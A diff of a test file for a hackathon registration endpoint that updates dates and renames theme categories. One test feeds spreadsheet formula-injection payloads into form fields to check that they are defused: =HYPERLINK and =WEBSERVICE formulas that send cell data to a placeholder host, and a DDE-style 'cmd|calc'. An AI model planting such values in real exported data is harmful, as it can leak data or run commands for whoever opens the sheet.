@@ -5,7 +5,7 @@ import assert from 'node:assert/strict';
 import { handle, MAX_PER_WINDOW, type Deps } from '../api/register.ts';
 import { validate, safeCell, clean, teamKey, COLUMNS } from '../src/lib/registration.ts';
 
-const OPEN = new Date('2026-12-22T10:00:00+05:30');
+const OPEN = new Date('2026-12-25T10:00:00+05:30');
 const FLOW = 'https://flow.example/trigger?sig=secret';
 
 function person(i: number, extra: Record<string, unknown> = {}) {
@@ -15,7 +15,7 @@ function good(over: Record<string, unknown> = {}) {
   return {
     turnstileToken: 'token-ok',
     website: '',
-    team: { name: 'Night Owls', size: '3', category: 'Inclusive India', fromUai: 'No', university: 'Example Institute', city: 'Pune', food: 'Yes' },
+    team: { name: 'Night Owls', size: '3', category: 'Inclusive Bharat', fromUai: 'No', university: 'Example Institute', city: 'Pune', food: 'Yes' },
     people: [person(1), person(2), person(3)],
     heardFrom: 'Instagram',
     consent: { shareDetails: true, adults: true },
@@ -62,8 +62,9 @@ test('a normal team registers and the flow gets a clean 14-column row', async ()
   const row = d.sent[0] as Record<string, string>;
   assert.deepEqual(Object.keys(row), [...COLUMNS]);
   assert.equal(row.teamId, out.teamId);                 // ID made on the server
-  assert.equal(row.submittedAt, '22 Dec 2026, 10:00 am'); // time from the server clock
+  assert.equal(row.submittedAt, '25 Dec 2026, 10:00 am'); // time from the server clock
   assert.equal(row.college, 'Example Institute, Pune');
+  assert.equal(row.category, 'Inclusive Bharat');
   assert.equal(row.food, 'Yes (Veg 3)');
   assert.equal(row.members.split('\n').length, 3);
 });
@@ -76,7 +77,7 @@ test('the flow link is never in the response', async () => {
 test('spreadsheet formulas are defused in every field', async () => {
   const d = deps();
   const evil = good({
-    team: { name: '=HYPERLINK("http://x/?"&J2,"Open")', size: '2', category: 'Inclusive India', fromUai: 'No', university: '=WEBSERVICE("http://x/"&I2)', city: '+Pune', food: 'No' },
+    team: { name: '=HYPERLINK("http://x/?"&J2,"Open")', size: '2', category: 'Inclusive Bharat', fromUai: 'No', university: '=WEBSERVICE("http://x/"&I2)', city: '+Pune', food: 'No' },
     people: [person(1, { name: '@SUM(9*9) Ravi', course: '-2+3' }), person(2, { name: '＝cmd|calc' })],
   });
   const res = await handle(req(evil), d);
@@ -89,10 +90,12 @@ test('spreadsheet formulas are defused in every field', async () => {
 });
 
 test('outside the registration window is refused, whatever the device clock says', async () => {
-  const before = await handle(req(good()), deps({ now: () => new Date('2026-12-20T23:59:00+05:30') }));
+  const before = await handle(req(good()), deps({ now: () => new Date('2026-12-24T23:59:59+05:30') }));
   const after = await handle(req(good()), deps({ now: () => new Date('2027-01-22T00:00:30+05:30') }));
   assert.equal(before.status, 403);
   assert.equal(after.status, 403);
+  const firstMinute = await handle(req(good()), deps({ now: () => new Date('2026-12-25T00:00:00+05:30') }));
+  assert.equal(firstMinute.status, 200);
   const lastMinute = await handle(req(good()), deps({ now: () => new Date('2027-01-21T23:59:00+05:30') }));
   assert.equal(lastMinute.status, 200);
 });
@@ -150,7 +153,7 @@ test('field rules: sizes, allowed values, formats, duplicates, consent', () => {
   assert.equal(status(bad({ team: { ...good().team, category: 'anything' } })), 400);
   assert.equal(status(bad({ team: { ...good().team, category: 'Not sure yet' } })), 400, '"Not sure yet" is no longer an option');
   assert.equal(status(bad({ team: { ...good().team, category: 'Physical AI' } })), 400, 'old categories are refused');
-  for (const theme of ['Inclusive India', 'Safe India', 'Smarter India']) assert.equal(status(bad({ team: { ...good().team, category: theme } })), 200, theme);
+  for (const theme of ['Inclusive Bharat', 'Safe Bharat', 'Smarter Bharat']) assert.equal(status(bad({ team: { ...good().team, category: theme } })), 200, theme);
   assert.equal(status(bad({ team: { ...good().team, name: 'x'.repeat(41) } })), 400);
   assert.equal(status(bad({ people: [person(1), person(2)] })), 400); // 3 declared, 2 given
   assert.equal(status(bad({ people: [person(1, { email: 'not-an-email' }), person(2), person(3)] })), 400);
